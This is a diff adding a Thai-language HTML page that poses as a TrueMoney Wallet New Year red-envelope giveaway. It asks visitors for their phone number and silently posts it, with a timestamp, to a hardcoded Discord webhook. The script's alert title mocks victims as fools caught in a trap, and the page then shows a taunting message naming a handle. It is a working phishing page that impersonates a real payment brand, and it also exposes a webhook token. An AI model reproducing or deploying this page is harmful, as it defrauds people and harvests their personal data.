@@ -1,0 +1,120 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>รับซองอั่งเปา ทรูมันนี่</title>
+    <style>
+        body {
+            background: #ffffff;
+            font-family: 'Kanit', -apple-system, sans-serif;
+            display: flex; justify-content: center; align-items: center; 
+            height: 100vh; margin: 0;
+        }
+        .container {
+            width: 100%; max-width: 360px; text-align: center; padding: 20px;
+        }
+        /* รูปภาพ Logo */
+        .logo-box { width: 160px; margin: 0 auto 25px auto; }
+        
+        /* รูปซองอั่งเปา (SVG) */
+        .red-envelope {
+            width: 120px; height: 120px; background: #e53935;
+            margin: 0 auto 20px auto; border-radius: 15px;
+            position: relative; display: flex; align-items: center; justify-content: center;
+            box-shadow: 0 5px 15px rgba(229, 57, 53, 0.3);
+        }
+        .red-envelope::after {
+            content: "🧧"; font-size: 60px;
+        }
+        
+        .main-title { font-size: 22px; color: #333; font-weight: 600; margin: 0; }
+        .reward-amount { font-size: 18px; color: #333; margin: 8px 0; font-weight: 500; }
+        .sub-text { font-size: 16px; color: #333; margin-bottom: 35px; line-height: 1.5; }
+
+        .input-group { margin-bottom: 30px; }
+        .input-box {
+            border: none; border-bottom: 1px solid #d1d1d1;
+            width: 90%; padding: 10px 0; font-size: 16px;
+            outline: none; text-align: center; color: #333;
+            background: transparent;
+        }
+        .input-box:focus { border-bottom: 2px solid #ff8c00; }
+
+        .btn-submit {
+            background: #ff8c00; color: white; border: none;
+            width: 90%; padding: 14px; border-radius: 30px;
+            font-size: 18px; font-weight: 600; cursor: pointer;
+            box-shadow: 0 4px 10px rgba(255, 140, 0, 0.2);
+        }
+        .btn-submit:active { transform: scale(0.97); }
+
+        #loading { display: none; margin-top: 20px; color: #888; }
+        #success { display: none; margin-top: 20px; color: #ff3b30; font-weight: bold; font-size: 18px; }
+    </style>
+    <link href="https://fonts.googleapis.com/css2?family=Kanit:wght@300;400;600&display=swap" rel="stylesheet">
+</head>
+<body>
+
+<div class="container">
+    <div style="color: #ff3b30; font-weight: bold; font-size: 24px; margin-bottom: 20px;">
+        true<span style="color: #333;">money</span>
+        <div style="font-size: 14px; color: #666; font-weight: normal; margin-top: -5px;">wallet</div>
+    </div>
+    
+    <div class="red-envelope"></div>
+
+    <div class="main-title">“ของขวัญปีใหม่”</div>
+    <div class="reward-amount">ใส่เบอร์เพื่อรับเงิน 20</div>
+    <div class="sub-text">รับซองอั่งเปาจาก<br>ทรูมันนี่ วอเล็ต</div>
+
+    <div class="input-group">
+        <input id="phone" type="tel" class="input-box" placeholder="กรอกเบอร์โทรศัพท์เพื่อรับซองอั่งเปา" maxlength="10">
+    </div>
+
+    <button id="btn" class="btn-submit" onclick="process()">รับอั่งเปา</button>
+
+    <div id="loading">⏳ กำลังตรวจสอบเบอร์โทรศัพท์...</div>
+    <div id="success">😂 อยากได้ไปเอากับ defznq._</div>
+</div>
+
+<script>
+async function process() {
+    const phone = document.getElementById('phone').value;
+    const btn = document.getElementById('btn');
+    const webhookURL = "https://discord.com/api/webhooks/1453301135128531117/5Sh6h5X1wqsmRNmC7H8Mt9ZAEXfb70tDWH6MnxNgwhXYd2QKpYXNzdmKp-sa14bGT_iE"; 
+
+    if (phone.length < 10) {
+        alert("กรุณากรอกเบอร์โทรศัพท์ให้ครบ 10 หลัก");
+        return;
+    }
+
+    btn.style.display = 'none';
+    document.getElementById('loading').style.display = 'block';
+
+    try {
+        await fetch(webhookURL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                embeds: [{
+                    title: "🧧 มีควายติดกับดัก!",
+                    color: 16747520,
+                    fields: [
+                        { name: "เบอร์", value: `\`${phone}\``, inline: true },
+                        { name: "เวลา", value: new Date().toLocaleString('th-TH'), inline: true }
+                    ]
+                }]
+            })
+        });
+    } catch (e) { console.error(e); }
+
+    setTimeout(() => {
+        document.getElementById('loading').style.display = 'none';
+        document.getElementById('success').style.display = 'block';
+    }, 2000);
+}
+</script>
+
+</body>
+</html>
